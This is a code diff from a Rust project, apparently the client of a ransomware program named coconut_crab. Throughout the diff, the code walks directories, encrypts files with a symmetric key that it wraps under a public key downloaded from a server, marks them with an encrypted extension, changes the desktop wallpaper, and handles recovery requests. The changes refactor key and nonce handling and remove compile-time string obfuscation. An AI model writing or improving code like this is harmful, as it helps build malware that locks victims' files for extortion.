@@ -11,8 +11,8 @@ use coconut_crab_lib::{
     web::{codes::RECOVERY_REQUEST_CODE, types::EncryptedSymKey},
 };
 use hex::encode;
-use purecrypto::zeroize::{Zeroize, Zeroizing};
 use tracing::{debug, error, info};
+use zeroize::{Zeroize, Zeroizing};
 
 mod canary;
 mod client;
@@ -25,7 +25,7 @@ use comm::{
 
 mod config;
 mod crypto;
-use crypto::{encrypt_string, encrypt_sym_key, generate_nonce, generate_sym_key};
+use crypto::{encrypt_string, encrypt_sym_key, generate_sym_key};
 
 mod decrypt;
 use decrypt::{DecryptConfig, spawn_decryption_handler};
@@ -48,11 +48,6 @@ mod ui;
 use ui::callback_handler_init;
 
 mod walker;
-
-#[macro_use]
-extern crate litcrypt2;
-extern crate alloc;
-use_litcrypt!();
 
 mod ui_generated {
     #![allow(
@@ -105,9 +100,8 @@ fn run() -> anyhow::Result<()> {
     let mut status = initialize_client(&exe_path_dir, &conn, preshared_secret)?;
     let thread_counts = thread_counts();
 
-    let mut sym_key = Zeroizing::new([0u8; 32]);
-
     if !status.state.is_complete() {
+        let mut sym_key = Zeroizing::new([0u8; 32]);
         setup_encryption_keys(
             &mut status,
             &mut sym_key,
@@ -115,25 +109,22 @@ fn run() -> anyhow::Result<()> {
             &conn,
             preshared_secret,
         )?;
-    }
+        let sym_key = Arc::new(sym_key);
+        let exe_path_dir = Arc::new(exe_path_dir);
+        let aad: Arc<[u8]> = Arc::from(status.encryption_aad.as_bytes());
 
-    let sym_key_arc = Arc::new(Zeroizing::new(*sym_key));
-    sym_key.zeroize();
-    let encrypted_extension: Arc<str> = Arc::from(config::ENCRYPTED_EXTENSION.as_str());
-    let exe_path_dir_arc = Arc::new(exe_path_dir);
-    let aad_arc: Arc<[u8]> = Arc::from(status.encryption_aad.as_bytes());
-
-    if !status.state.is_complete() {
         run_encryption_pipeline(EncryptionPipeline {
             status: &mut status,
-            sym_key: &sym_key_arc,
-            exe_path_dir: &exe_path_dir_arc,
+            sym_key: &sym_key,
+            exe_path_dir: &exe_path_dir,
             thread_counts: &thread_counts,
             conn: &conn,
             preshared_secret,
-            aad: &aad_arc,
+            aad: &aad,
         })?;
     }
+
+    let encrypted_extension: Arc<str> = Arc::from(config::ENCRYPTED_EXTENSION.as_str());
 
     if config::SET_WALLPAPER {
         set_icon_wallpaper();
@@ -195,7 +186,7 @@ fn setup_encryption_keys(
         **sym_key = *key;
     } else {
         debug!("Encryption not previously started");
-        **sym_key = generate_sym_key();
+        **sym_key = generate_sym_key()?;
 
         let asym_pub_key = download_asym_pub_key(conn).context("unable to download public key")?;
 
@@ -224,14 +215,12 @@ fn setup_encryption_keys(
             return Err(error.context("failed to upload symmetric key"));
         }
 
-        let full_nonce_bytes = generate_nonce();
-        status.symmetrically_encrypted_id_nonce = encode(full_nonce_bytes);
-        let (id_ciphertext, id_tag) = encrypt_string(
+        let (id_ciphertext, id_tag, id_nonce) = encrypt_string(
             status.id.as_str(),
             sym_key,
-            &full_nonce_bytes,
             status.encryption_aad.as_bytes(),
-        );
+        )?;
+        status.symmetrically_encrypted_id_nonce = encode(id_nonce);
         status.symmetrically_encrypted_id = encode(id_ciphertext);
         status.symmetrically_encrypted_id_tag = encode(id_tag);
     }
